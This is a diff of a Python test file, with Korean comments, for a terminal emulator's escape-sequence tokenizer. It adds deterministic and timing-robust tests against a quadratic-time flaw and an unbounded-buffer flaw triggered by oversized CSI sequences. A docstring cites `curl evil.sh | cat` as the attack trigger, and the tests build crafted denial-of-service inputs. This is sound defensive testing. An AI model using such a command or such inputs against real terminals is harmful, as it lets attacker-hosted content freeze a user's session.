@@ -11,6 +11,7 @@
 """
 import glob
 import os
+import sys
 import time
 
 import harness  # noqa: F401 (경로 설정)
@@ -251,22 +252,146 @@ async def test_csi_excess_params_not_quadratic():
     트리거는 `curl evil.sh | cat` 한 번이면 충분했다.
 
     **절대 시간이 아니라 스케일링 비율**을 본다 — 느린 CI 러너에서 플레이크가 나지
-    않으면서 O(N²) 는 확실히 잡는다(이차면 비율 4.0, 선형이면 ~2.0)."""
-    def feed_secs(kb):
-        n = kb * 1024 // 2
-        data = b"\x1b[" + b"1;" * n + b"H"          # H=cursor_position, arity 2
-        p = Pane(-1, -1, 80, 24)
-        t0 = time.perf_counter()
-        p.feed(data)
-        return time.perf_counter() - t0
+    않으면서 O(N²) 는 확실히 잡는다(이차면 비율 4.0, 선형이면 ~2.0).
 
-    t1 = feed_secs(64)
-    t2 = feed_secs(128)                              # 입력 2배
+    ⚠ 그 비를 **한 번씩 잰 벽시계 표본 둘**로 내던 종전 식은 부하에서 흔들렸다(pytmux-1055 ·
+    macOS 부하 ~24~32 에서 모듈 20회 중 2회 「입력 2배에 시간 3.1배 · 3.5배」 — 러너의 재시도가 받아 줬을
+    뿐이다). 형제 편과 **같은 자**(`_csi_growth`)로 잰다 — 무엇이 달라졌는지는 그 머리말.
+
+    ☠ **이 편은 F1 회귀를 혼자서는 못 문다**(2026-12-24 변이 실측 — 옛 pop 루프를 `_call_csi` 에
+    되살려도 통과한다). F2 상한(`_RAW_MAX`)이 `_call_csi` 에 닿는 파라미터 수를 묶은 뒤로 pop 루프의
+    비용은 「입력에 대해 이차」가 아니라 「시퀀스마다 상수」가 됐고, 기울기는 상수를 못 본다
+    (Windows 실측 · macOS 에서도 판정은 같다):
+        변이                     이 편    4KB CSI 200개    128KB CSI 하나
+        없음                      통과     0.04s            0.0005s
+        옛 pop 루프               통과     1.31s(×32)       0.006s
+        상한 제거                 통과     0.03s            0.005s
+        옛 pop 루프 + 상한 제거   실패     —                7.0s(입력 2배에 3.9배)
+    ⇒ 둘이 **함께** 무너져야 이차가 되고, 이 편이 무는 것은 그 한 칸뿐이다. 각각은 아래 두 편이
+    시간 없이 문다 — `test_csi_excess_params_reach_the_handler_once`(pop 루프 = 핸들러 시도 횟수)와
+    `test_csi_excess_params_are_capped_before_dispatch`(상한 = `_call_csi` 에 닿는 파라미터 수).
+    이 편을 남기는 까닭은 그 둘이 못 보는 것 하나다: `Pane.feed` **전체 길**(토크나이저의 구간 흡수 ·
+    `_dispatch_csi` · 패널 쪽 스캔)이 이 모양의 입력에 선형인가 — 어느 층이든 이차가 되면 문다."""
+    def feed_excess_params(pane, n):
+        pane.feed(b"\x1b[" + b"1;" * n + b"H")      # H=cursor_position, arity 2
+
     # 선형이면 ~2배. 이차면 ~4배. 3.0 을 경계로 두면 러너 노이즈엔 둔감하고 O(N²)엔 민감.
-    ratio = t2 / max(t1, 1e-6)
-    assert ratio < 3.0, f"입력 2배에 시간 {ratio:.1f}배 — O(N²) 회귀(F1)"
+    # n = 파라미터 수: 32768(64KB) 과 그 2배(128KB).
+    ratio, _ = _csi_growth(lambda: Pane(-1, -1, 80, 24), n=64 * 1024 // 2,
+                           feed=feed_excess_params)
+    assert ratio < _CSI_GROWTH_MAX, f"입력 2배에 시간 {ratio:.1f}배 — O(N²) 회귀(F1)"
     # 절대 상한은 아주 넉넉히(행 자체를 잡는 안전망). 수정 후 실측 0.023s.
+    pane = Pane(-1, -1, 80, 24)
+    t0 = time.perf_counter()
+    feed_excess_params(pane, 128 * 1024 // 2)
+    t2 = time.perf_counter() - t0
     assert t2 < 2.0, f"128KB CSI feed 가 {t2:.2f}s — F1 회귀 의심"
+
+
+class _FixedArityHandler:
+    """인자수가 고정된 CSI 핸들러의 대역 — **시도마다** 받은 인자 수를 적는다.
+
+    진짜 핸들러(`cursor_position(line, column)` 같은 파이썬 함수)는 인자가 넘치면 본문에
+    들어가기 **전에** TypeError 를 내므로 「몇 번 시도됐나」를 안에서 셀 수 없다. 이 대역은
+    같은 계약(선언한 인자수 · 넘치면 TypeError)을 지키면서 시도를 센다. `_call_csi` 가
+    인자수를 읽는 길(`inspect.signature`)에는 `__signature__` 로 답한다.
+    """
+    def __init__(self, arity):
+        import inspect
+        self.arity = arity
+        self.attempts = []
+        self.__signature__ = inspect.Signature([
+            inspect.Parameter(f"p{i}", inspect.Parameter.POSITIONAL_OR_KEYWORD, default=None)
+            for i in range(arity)])
+
+    def __call__(self, *args, **kw):
+        self.attempts.append(args)
+        if len(args) > self.arity:
+            raise TypeError(f"takes {self.arity} positional arguments but {len(args)} were given")
+
+
+def _tok_with_handler(final, handler):
+    """진짜 토크나이저의 CSI 표에서 `final` 한 칸만 `handler` 로 바꿔 돌려준다."""
+    tok = VTTokenizer(NativeScreen(80, 24))
+    tok._csi[final] = handler
+    return tok
+
+
+async def test_csi_excess_params_reach_the_handler_once():
+    """[보안 F1 · 결정적] 파라미터가 넘치는 CSI 는 핸들러를 **한 번만** 부른다 — 여분은 한 번에 자른다.
+
+    F1 의 결함은 「넘친 파라미터를 뒤에서 하나씩 떼며 다시 부른다」였다(pop 루프 — 파라미터 N개에
+    시도 N번 · 시도마다 N-튜플을 다시 쌓는다). 위 기울기 편은 F2 상한 뒤로 그것을 못 문다(그 머리말의
+    표) — 그런데 상한 안에서도 값은 그대로 든다: 4KB 짜리 CSI 하나에 시도 2048번, 그런 시퀀스로 찬
+    출력 1MB 에 이벤트 루프 1.6초(고친 식 0.05초 · Windows 실측). 그래서 **시간이 아니라 시도 횟수**를 센다.
+
+    변이 확인(2026-12-24): `_call_csi` 를 옛 pop 루프로 되돌리면 아래 세 경우의 시도가 2번·2048번·
+    4096번이 되어 떨어지고, 슬라이스(`p = p[:lim]`) 한 줄만 지우면 「넘친 채로 한 번 부르고
+    버린다」(인자 3개가 닿았다)로 떨어진다.
+    """
+    cap = VTTokenizer._RAW_MAX
+    # (핸들러 인자수, 먹일 원시 파라미터, 핸들러에 닿아야 할 인자)
+    cases = (
+        (2, "5;7;9", (5, 7)),                               # 하나 넘침 — 평범한 고장 시퀀스
+        (2, "5;7" + ";1" * cap, (5, 7)),                    # 상한까지 찬 `N;` — 파라미터 2049개
+        (1, "3" + ";" * (2 * cap), (3,)),                   # 빈 파라미터로 가장 촘촘히 — 4096개
+    )
+    for arity, raw, want in cases:
+        h = _FixedArityHandler(arity)
+        try:
+            tok = _tok_with_handler("H", h)
+            tok.feed(b"\x1b[" + raw.encode() + b"H")
+        finally:
+            VTTokenizer._ARITY_CACHE.pop(h, None)           # 클래스 캐시에 대역을 남기지 않는다
+        label = f"arity={arity} raw={raw[:12]}…({len(raw)}자)"
+        assert len(h.attempts) == 1, (
+            f"{label}: 핸들러를 {len(h.attempts)}번 시도했다 — 여분을 하나씩 떼는 pop 루프(F1)")
+        assert h.attempts[0] == want, (
+            f"{label}: 핸들러에 인자 {len(h.attempts[0])}개가 닿았다(머리 {h.attempts[0][:4]}) — "
+            f"앞의 {arity}개 {want} 만 닿아야 한다")
+    # 진짜 핸들러로 끝까지: 자른 결과는 「앞의 arity 개」다(pop 루프의 수렴값과 같다 — 거동 불변).
+    tok = VTTokenizer(NativeScreen(80, 24))
+    tok.feed(b"\x1b[5;7" + b";1" * cap + b"H")
+    assert (tok.screen.cursor.y, tok.screen.cursor.x) == (4, 6), (
+        tok.screen.cursor.y, tok.screen.cursor.x)
+
+
+async def test_csi_excess_params_are_capped_before_dispatch():
+    """[보안 F1·F2 · 결정적] 아무리 긴 CSI 도 `_call_csi` 에 닿는 파라미터 수는 상한이 묶는다.
+
+    위 기울기 편이 조용한 까닭이 바로 이 성질이다 — `_raw` 가 `_RAW_MAX` 글자에서 잘리므로 파라미터는
+    많아야 `_RAW_MAX + 1` 개다(`;` 만 4096개일 때). 그 성질을 **직접** 못박는다: 이것이 풀리면
+    파라미터 수가 다시 입력 길이를 따라가고, `_call_csi` 이후의 어떤 «파라미터마다» 비용도 공격자가
+    고르는 크기가 된다. 미종결 CSI 의 `_raw` 길이는 `test_csi_raw_param_buffer_bounded` 가 재고,
+    여기서는 **종결된** CSI 가 디스패치에 싣고 가는 양을 잰다(통째로 · 청크로 쪼개서 — 구간 흡수가
+    feed 마다 남은 자리를 다시 셈하는 길).
+
+    변이 확인(2026-12-24): 구간 흡수의 상한(`room`)을 풀면 닿는 수가 20481개(`1;` 꼴)로 떨어진다.
+    """
+    cap = VTTokenizer._RAW_MAX
+
+    class _Spy(VTTokenizer):
+        def _call_csi(self, fn, params, *, private):
+            self.seen.append(len(params))
+            return super()._call_csi(fn, params, private=private)
+
+    n = 10 * cap                                            # 상한을 한참 넘는 본문
+    shapes = (("1;" * (n // 2), cap // 2 + 1), (";" * n, cap + 1))
+    for body, most in shapes:
+        whole = b"\x1b[" + body.encode() + b"H"
+        for step in (len(whole), 1000, 7):
+            tok = _Spy(NativeScreen(80, 24))
+            tok.seen = []
+            for i in range(0, len(whole), step):
+                tok.feed(whole[i:i + step])
+            label = f"본문 {body[:4]!r}… {len(body)}자 · 청크 {step}바이트"
+            assert len(tok.seen) == 1, f"{label}: 디스패치 {len(tok.seen)}번"
+            assert tok.seen[0] <= most, (
+                f"{label}: `_call_csi` 에 파라미터 {tok.seen[0]}개가 닿았다 — 상한은 {most}개"
+                f"(_RAW_MAX={cap}) · CSI 본문 상한이 풀렸다(F2)")
+            assert tok.seen[0] > VTTokenizer._arity(tok._csi["H"]), (
+                f"{label}: 시험 전제 — 파라미터가 핸들러 인자수를 넘어야 한다({tok.seen[0]}개)")
+            assert len(tok._raw) <= cap, f"{label}: _raw {len(tok._raw)}자"
 
 
 # ── 미종결 CSI 의 «기울기»를 재는 자 (pytmux-433) ─────────────────────────────
@@ -280,40 +405,115 @@ async def test_csi_excess_params_not_quadratic():
 # 재는 상태」와 구별이 안 된다** — 그래서 양성 대조군을 아래에 함께 둔다.
 _CSI_GROWTH_MAX = 3.0
 _CSI_GROWTH_N = 1_000_000
+#: 「아직 모른다」의 띠 — 선형(×2)과 이차(×4)의 가운데다. 비가 여기 들면 **판정하지 않고
+#: 더 잰다**(pytmux-1055). 문턱(_CSI_GROWTH_MAX)은 그대로 3.0 이다 — 이 띠는 문턱을 넓히는
+#: 것이 아니라 「문턱 근처의 값은 한두 표본으로는 못 믿는다」를 적은 것이다.
+_CSI_GROWTH_UNSURE = (2.5, 3.5)
+#: 회차 수의 (최소, 최대). 한 회차 = 크기 n 한 번 + 2n 한 번.
+_CSI_GROWTH_ROUNDS = (2, 6)
+#: n 쪽 표본의 최소 길이(초). 이보다 짧으면 **크기를 키워** 다시 잰다(pytmux-1055).
+#: 몇 ms 짜리 표본은 문맥 전환 한 번에 배로 부푼다 — 실측(macOS 부하 36~50): 진짜 토크나이저의
+#: 1M 표본은 CPU 2~4ms 였고(pytmux-888 이 파라미터를 뭉텅이로 담게 된 뒤 — 이 가드를 세울 때는
+#: 1M+2M 이 0.75s 였다) 그 비는 CPU 시계로도 0.89~3.88 로 흩어져 150번 중 11번이 3.0 을 넘었다.
+#: ⇒ 가드가 「없는 회귀」를 신고할 자리였다. 표본이 길어지면 같은 방해가 차지하는 몫이 준다.
+_CSI_GROWTH_MIN_SAMPLE = 0.05
+#: 크기를 키우는 한도 — 처음 n 의 몇 배까지. (이차 회귀가 있으면 처음 크기에서 이미 길어 안 큰다.)
+_CSI_GROWTH_MAX_SCALE = 64
 
 
 def _feed_unterminated_csi(sink, n):
     """종결자 **없는** `ESC[` + `1`×n 을 64KB 청크로 먹인다."""
+    if n > 4 * 65536:
+        # 자가 표본을 키우면 n 이 수천만이 된다 — 그 크기의 bytes 를 통째로 만들지 않고 같은
+        # 청크를 되먹인다. 바이트 흐름과 청크 경계는 아래 「통째로」 식과 **같다**.
+        ones = b"1" * 65536
+        sink.feed(b"\x1b[" + ones[:65534])
+        whole, rest = divmod(n - 65534, 65536)
+        for _ in range(whole):
+            sink.feed(ones)
+        if rest:
+            sink.feed(ones[:rest])
+        return
     big = b"[" + b"1" * n
     for i in range(0, len(big), 65536):
         sink.feed(big[i:i + 65536])
 
 
-def _csi_growth(make_sink, n=_CSI_GROWTH_N, attempts=2):
-    """t(2n)/t(n) 과 **2n 회차의 sink** 를 돌려준다.
+def _work_clock():
+    """「이 스레드가 실제로 일한 시간」을 재는 시계(pytmux-1055).
 
-    부하 스파이크가 두 표본 중 한 쪽만 때리면 비가 흔들린다. 그래서 문턱을 넘은
-    회차만 한 번 더 재고 **작은 비**를 쓴다 — 부하는 시간을 늘리기만 하므로 여러
-    표본의 최솟값이 곧 「가장 덜 방해받은 표본」이다. 통과하는 회차는 한 번만 재므로
-    값이 안 비싸다(실측 이 상자 1M+2M = 0.75s).
+    벽시계(`perf_counter`)는 **남이 CPU 를 쓰는 동안 밀려나 있던 시간**까지 센다. 부하가
+    높은 상자에서 그 몫이 표본마다 달라 비가 흔들린다 — macOS 에서 이차 싱크(100k/200k)의
+    한 번짜리 비를 150번씩 쟀더니(2026-12-24):
+        부하 ~22   벽시계 2.63~5.78(3.0 아래 6번)    스레드 CPU 3.05~4.76(3.0 아래 0번)
+        부하 36~50 벽시계 1.77~7.90(3.0 아래 15번)   스레드 CPU 2.87~5.00(3.0 아래 2번)
+    재려는 것이 「입력 2배에 **일**이 몇 배인가」라 CPU 시간이 더 맞는 축이기도 하다. 시계만으로
+    끝나지는 않는다(둘째 줄의 2번) — 나머지는 `_csi_growth` 의 회차·크기 규칙이 받는다.
+
+    ⚠ Windows 는 벽시계를 쓴다 — `thread_time`(GetThreadTimes)이 15.625ms 눈금으로만 올라
+    100ms 짜리 표본에 ±16% 의 양자화 오차를 얹는다(실측). 그쪽의 흔들림은 아래 `_csi_growth`
+    의 「최선 표본끼리의 비 + 모호하면 더 잰다」가 받는다.
     """
-    _feed_unterminated_csi(make_sink(), 100_000)     # 예열 — 첫 표본은 늘 부풀어 있다
-    best, sink = None, None
-    for _ in range(attempts):
-        s1 = make_sink()
-        t0 = time.perf_counter()
-        _feed_unterminated_csi(s1, n)
-        t1 = time.perf_counter() - t0
-        s2 = make_sink()
-        t0 = time.perf_counter()
-        _feed_unterminated_csi(s2, 2 * n)
-        t2 = time.perf_counter() - t0
-        ratio = t2 / max(t1, 1e-6)
-        if best is None or ratio < best:
-            best, sink = ratio, s2
-        if best < _CSI_GROWTH_MAX:
+    if sys.platform == "win32" or not hasattr(time, "thread_time"):
+        return time.perf_counter
+    return time.thread_time
+
+
+def _csi_growth(make_sink, n=_CSI_GROWTH_N, clock=None, feed=_feed_unterminated_csi):
+    """t(2n)/t(n) 과 **2n 회차의 sink** 를 돌려준다 — 가드와 양성 대조군이 **같이 쓰는 자**.
+
+    재는 일은 `feed(sink, 크기)` 다(기본 = 미종결 CSI · F1 편은 과다 파라미터 CSI 를 꽂는다).
+
+    부하는 시간을 **늘리기만** 한다. 그러니 크기마다 여러 번 잰 것 중 **가장 짧은 표본**이
+    「가장 덜 방해받은 표본」이고, 비는 그 둘로 낸다(`min t(2n) / min t(n)`). 회차를 더할수록
+    두 최솟값이 참값으로 **위에서** 내려와 붙는다 — 선형은 ×2 로, 이차는 ×4 로.
+
+    ⛔ 「회차마다 비를 내고 그중 작은 것」(종전 식)을 쓰지 않는다(pytmux-1055). 스파이크가
+    **n 쪽 표본만** 때리면 그 회차의 비가 작아지는데, 작은 비를 고르는 식은 그것을 그대로
+    집는다 — 가드에는 「통과 쪽으로 기운 자」였고(이차를 2.9 로 읽고 통과시킨다), 한 번만 재던
+    양성 대조군은 바로 그 값으로 떨어졌다(macOS 부하 ~20 · 「O(n²) 를 2.9배로 재」).
+
+    회차는 최소 `_CSI_GROWTH_ROUNDS[0]` 번, 비가 `_CSI_GROWTH_UNSURE` 띠 안이면 띠를 벗어날
+    때까지(최대 `[1]` 번) 더 잰다. 멈추는 규칙이 **위아래 대칭**이라 「바라는 답이 나올 때까지
+    다시 재기」가 아니다 — 가드도 대조군도 같은 규칙으로 멈춘다. 최대 회차까지 모호하면
+    그 값을 그대로 돌려준다(판정은 호출부의 문턱이 한다).
+
+    재기 전에 **크기를 고른다**: n 쪽 표본이 `_CSI_GROWTH_MIN_SAMPLE` 보다 짧으면 n 을 배로 키운다
+    (처음 n 의 `_CSI_GROWTH_MAX_SCALE` 배까지). 재는 코드가 빨라져도 자가 「몇 ms 의 잡음」을
+    재는 자리로 조용히 내려앉지 않게 하는 장치다(그 상수의 주석). 이 표본은 예열을 겸한다 —
+    첫 표본은 늘 부풀어 있다.
+
+    고친 자를 macOS 부하 26~36 에서 대 본 값(2026-12-24 · 오판 0): 진짜 토크나이저 40번
+    1.77~2.31(크기 ×32 · 2회차) · F1 과다 파라미터 40번 1.36~2.18 · 이차 대조군 30번 3.49~4.19
+    (2~6회차 — 참값 ~3.6 이 띠의 위 끝에 가까워 가끔 끝까지 잰다 · 그때 벽시계 8초).
+
+    `clock` 은 시험이 가짜 시계를 꽂는 자리다(아래 `test_csi_growth_ruler_*`).
+    """
+    clock = clock or _work_clock()
+    limit = n * _CSI_GROWTH_MAX_SCALE
+    while True:
+        t0 = clock()
+        feed(make_sink(), n)
+        if clock() - t0 >= _CSI_GROWTH_MIN_SAMPLE or n >= limit:
             break
-    return best, sink
+        n *= 2
+    lo, hi = _CSI_GROWTH_UNSURE
+    least, most = _CSI_GROWTH_ROUNDS
+    t1 = t2 = float("inf")
+    ratio, sink = None, None
+    for done in range(1, most + 1):
+        s1 = make_sink()
+        t0 = clock()
+        feed(s1, n)
+        t1 = min(t1, clock() - t0)
+        sink = make_sink()
+        t0 = clock()
+        feed(sink, 2 * n)
+        t2 = min(t2, clock() - t0)
+        ratio = t2 / max(t1, 1e-6)
+        if done >= least and not lo < ratio < hi:
+            break
+    return ratio, sink
 
 
 async def test_csi_raw_param_buffer_bounded():
@@ -347,6 +547,11 @@ async def test_csi_growth_guard_bites_on_quadratic():
     쥐고 있어 CPython 의 「refcount 1 이면 제자리에서 잇는다」 최적화가 **안 걸리므로**
     이것은 실제로 이차다(이 상자 실측 50k=0.026s · 100k=0.098s · 200k=0.532s).
     같은 자(_csi_growth)로 재서 문턱을 넘는지 본다.
+
+    ⚠ 이 편이 부하에서 떨어졌었다(pytmux-1055 · macOS 부하 ~20 · 「2.9배」). 싱크는 그때도
+    이차였고 **자가 한 표본에 기대고 있었다** — 고친 곳은 자(`_csi_growth` 머리말)이고 문턱과
+    싱크는 그대로다. 자가 스파이크를 견디는지는 아래 `test_csi_growth_ruler_*` 가 가짜 시계로
+    (= 부하 없이 · 결정적으로) 잰다.
     """
     class _QuadraticSink:
         def __init__(self):
@@ -356,9 +561,140 @@ async def test_csi_growth_guard_bites_on_quadratic():
             for b in data:
                 self._raw += chr(b)
 
-    # ⚠ 이차라 크기를 키우면 초가 아니라 분이 된다 — 100k/200k 로 잰다(합 0.6s 대).
-    ratio, _ = _csi_growth(_QuadraticSink, n=100_000, attempts=1)
+    # ⚠ 이차라 크기를 키우면 초가 아니라 분이 된다 — 100k/200k 로 잰다(한 회차 0.6s 대).
+    ratio, _ = _csi_growth(_QuadraticSink, n=100_000)
     assert ratio >= _CSI_GROWTH_MAX, f"O(n²) 를 {ratio:.1f}배로 재 — 가드가 안 문다"
+
+
+# ── 자(_csi_growth) 자체를 재는 편 — 가짜 시계 (pytmux-1055) ───────────────────
+# 위 두 편은 진짜 시간을 재므로 「자가 부하 스파이크에 속는가」를 **부하가 있을 때만** 드러낸다
+# (그것이 1055 다 — 한 상자의 한 회차에서만 떨어졌다). 여기서는 시계를 대본으로 바꿔 같은
+# 스파이크를 **매번 똑같이** 일으킨다: 싱크가 먹은 양만큼 가짜 시계를 밀고, 대본이 고른
+# 표본만 «부풀린다». 그러면 자의 산수(최선 표본끼리의 비 · 모호하면 더 잰다 · 끝은 있다)가
+# 시간과 무관하게 고정된다.
+
+def _scripted_growth(order, spikes, unit=1.0, n=100_000):
+    """차수 `order`(1=선형 · 2=이차)짜리 가짜 싱크를 `_csi_growth` 로 잰다.
+
+    `spikes` 는 {표본 번호: 배수} 다. 표본은 재는 차례대로 0,1,2,… 이고(크기를 고르는 첫
+    표본은 안 센다) 짝수가 n 쪽 · 홀수가 2n 쪽이다 — 0·1 이 1회차, 2·3 이 2회차. 돌려주는
+    것은 (비, 잰 표본 수, 먹인 가장 큰 크기). 가짜 시간의 단위는 「n 쪽 표본 = `unit` 초」다.
+    """
+    now = [0.0]
+    made = [-1]                                       # 첫 make_sink() 는 크기 고르기다(-1)
+
+    class _Sink:
+        def __init__(self):
+            self.fed = 0
+            self.scale = spikes.get(made[0], 1.0)
+            made[0] += 1
+
+        def feed(self, data):
+            before, self.fed = self.fed, self.fed + len(data)
+            now[0] += self.scale * unit * (self.fed ** order - before ** order) / n ** order
+            sizes.add(self.fed)
+
+    sizes = set()
+    ratio, _ = _csi_growth(_Sink, n=n, clock=lambda: now[0])
+    return ratio, made[0], max(sizes) - 2             # `ESC[` 두 바이트는 크기에서 뺀다
+
+
+async def test_csi_growth_ruler_reads_the_true_slope_when_undisturbed():
+    """대조군 — 스파이크가 없으면 선형은 ×2 · 이차는 ×4 로 읽고, 최소 회차에서 멈춘다."""
+    least = _CSI_GROWTH_ROUNDS[0]
+    for order, want in ((1, 2.0), (2, 4.0)):
+        ratio, samples, _ = _scripted_growth(order, {})
+        assert abs(ratio - want) < 0.01, f"차수 {order} 를 {ratio:.2f}배로 읽었다"
+        assert samples == 2 * least, f"모호하지 않은데 {samples}표본을 쟀다"
+
+
+async def test_csi_growth_ruler_grows_a_sample_that_is_too_short():
+    """표본이 너무 짧으면 크기를 키워 잰다 — 그리고 한도가 있다(pytmux-1055).
+
+    ① n 쪽 표본이 최소 길이의 1/10 이면 n 을 배로 키워 **최소 길이를 넘긴 크기**로 잰다
+       (16배 = 최소 길이의 1.6배). 안 키우면 진짜 토크나이저의 가드가 2ms 짜리 표본을 잰다.
+    ② 이미 충분히 긴 표본은 안 키운다(이차 회귀는 처음 크기에서 이미 길다 — 키우면 분이 된다).
+    ③ 아무리 키워도 짧으면 한도에서 멈춘다(끝없이 키우지 않는다).
+    """
+    n = 100_000
+    short = _CSI_GROWTH_MIN_SAMPLE / 10
+    ratio, _, biggest = _scripted_growth(1, {}, unit=short, n=n)
+    assert biggest == 2 * 16 * n, f"짧은 표본을 n×{biggest // (2 * n)} 로 쟀다 — 16배로 커야 한다"
+    assert abs(ratio - 2.0) < 0.01, f"키운 크기에서 선형을 {ratio:.2f}배로 읽었다"
+    _, _, biggest = _scripted_growth(2, {}, unit=_CSI_GROWTH_MIN_SAMPLE, n=n)
+    assert biggest == 2 * n, f"충분히 긴 표본을 n×{biggest // (2 * n)} 로 키웠다"
+    _, _, biggest = _scripted_growth(1, {}, unit=_CSI_GROWTH_MIN_SAMPLE / 200, n=n)
+    assert biggest == 2 * _CSI_GROWTH_MAX_SCALE * n, (
+        f"한도(×{_CSI_GROWTH_MAX_SCALE})를 안 지켰다 — n×{biggest // (2 * n)}")
+
+
+async def test_unterminated_csi_feed_is_one_stream_in_both_shapes():
+    """`_feed_unterminated_csi` 의 「청크를 되먹이는」 갈래가 「통째로 만들어 자르는」 갈래와
+    **같은 청크열**을 낸다 — 자가 표본을 키웠을 때 재는 대상이 달라지지 않게(pytmux-1055)."""
+    class _Recorder:
+        def __init__(self):
+            self.chunks = []
+
+        def feed(self, data):
+            self.chunks.append(bytes(data))
+
+    for n in (4 * 65536 + 1, 65534 + 4 * 65536, 5 * 65536 - 3, 5 * 65536 + 7):
+        rec = _Recorder()
+        _feed_unterminated_csi(rec, n)
+        big = b"\x1b[" + b"1" * n
+        want = [big[i:i + 65536] for i in range(0, len(big), 65536)]
+        assert rec.chunks == want, (
+            f"n={n}: 청크 {len(rec.chunks)}개 · 길이 {[len(c) for c in rec.chunks][-3:]} — "
+            f"통째로 식은 {len(want)}개 · {[len(c) for c in want][-3:]}")
+
+
+async def test_csi_growth_clock_does_not_count_time_spent_off_cpu():
+    """자의 시계는 「CPU 에서 밀려나 있던 시간」을 안 센다(`_work_clock` · pytmux-1055).
+
+    부하가 하는 일이 그것이다 — 표본 한가운데서 이 스레드를 내려놓는다. `sleep` 으로 같은 일을
+    결정적으로 일으켜, 그 시간이 표본에 안 들어가는지 본다(벽시계면 0.2초가 그대로 든다).
+    """
+    if sys.platform == "win32" or not hasattr(time, "thread_time"):
+        skip("스레드 CPU 시계를 못 쓰는 플랫폼 — 벽시계로 잰다(Windows 는 눈금이 15.6ms · "
+             "_work_clock 머리말)")
+    clock = _work_clock()
+    t0 = clock()
+    time.sleep(0.2)
+    off = clock() - t0
+    assert off < 0.05, f"쉬고 있던 0.2초 중 {off:.3f}초를 일한 시간으로 셌다"
+
+
+async def test_csi_growth_ruler_survives_a_spike_on_one_sample():
+    """스파이크가 **한 표본만** 때려도 판정이 안 뒤집힌다 — 1055 의 모양 그대로.
+
+    ① 이차 싱크의 n 쪽 첫 표본이 1.4배로 부풀면 그 회차의 비는 4/1.4 = 2.86 이다(실측 「2.9배」
+       가 이것이다). 한 번만 재는 자 · 「회차별 비 중 작은 것」을 고르는 자는 그 값을 낸다.
+    ② 선형 싱크의 2n 쪽 첫 표본이 1.6배로 부풀면 그 회차의 비는 3.2 다 — 한 번만 재는 자는
+       없는 회귀를 신고한다.
+    """
+    ratio, _, _ = _scripted_growth(2, {0: 1.4})
+    assert ratio >= _CSI_GROWTH_MAX and abs(ratio - 4.0) < 0.01, (
+        f"n 쪽 스파이크 하나에 이차를 {ratio:.2f}배로 읽었다 — 가드가 통과 쪽으로 기운다")
+    ratio, _, _ = _scripted_growth(1, {1: 1.6})
+    assert ratio < _CSI_GROWTH_MAX and abs(ratio - 2.0) < 0.01, (
+        f"2n 쪽 스파이크 하나에 선형을 {ratio:.2f}배로 읽었다 — 없는 회귀를 신고한다")
+
+
+async def test_csi_growth_ruler_keeps_measuring_while_unsure_then_stops():
+    """비가 「모호한 띠」 안이면 더 재고, 그래도 끝은 있다.
+
+    ① 최소 회차(2)의 n 쪽 표본이 **둘 다** 부풀면 그때까지의 비는 2.86(띠 안)이다 — 거기서
+       멈추면 이차를 놓친다. 3회차의 깨끗한 표본 하나로 4.0 이 된다.
+    ② n 쪽이 **끝까지** 부풀어 있으면(= 그 상자에서는 못 잰다) 최대 회차에서 멈추고 읽은 값을
+       그대로 돌려준다 — 무한히 재지도, 값을 지어내지도 않는다.
+    """
+    least, most = _CSI_GROWTH_ROUNDS
+    ratio, samples, _ = _scripted_growth(2, {0: 1.4, 2: 1.4})
+    assert abs(ratio - 4.0) < 0.01, f"모호한데 더 재지 않았다 — {ratio:.2f}배"
+    assert samples == 2 * (least + 1), f"{samples}표본 — 띠를 벗어난 회차에서 멈춰야 한다"
+    ratio, samples, _ = _scripted_growth(2, {2 * i: 1.4 for i in range(most)})
+    assert samples == 2 * most, f"최대 회차({most})를 넘겨 쟀다 — {samples}표본"
+    assert abs(ratio - 4.0 / 1.4) < 0.01, f"끝까지 부푼 표본을 {ratio:.2f}배로 읽었다"
 
 
 async def test_osc_split_across_feeds_matches_pyte():
